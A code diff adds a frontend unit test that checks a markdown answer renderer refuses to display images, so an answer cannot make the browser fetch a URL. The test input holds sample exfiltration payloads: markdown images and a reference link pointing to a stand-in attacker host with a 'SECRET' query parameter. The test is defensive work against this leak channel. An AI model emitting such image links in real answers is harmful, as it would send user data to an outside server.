@@ -90,6 +90,19 @@ describe("XSS safety and no invented scores", () => {
     expect(safeLink).toHaveAttribute("rel", "noopener noreferrer");
   });
 
+  it("never renders a markdown image, so an answer cannot make the browser fetch a URL (F8)", () => {
+    const { container } = render(
+      <MarkdownAnswer
+        text={
+          "Twenty days. ![status](https://evil.example/log?d=SECRET) ![ref][r]\n\n[r]: https://evil.example/r?d=SECRET"
+        }
+      />,
+    );
+    expect(container.querySelector("img")).toBeNull();
+    expect(container.innerHTML).not.toContain("evil.example");
+    expect(container.textContent).toContain("Twenty days.");
+  });
+
   it("renders document title with markup as text and renders no invented score elements", () => {
     const { container } = render(
       <DocumentsTable
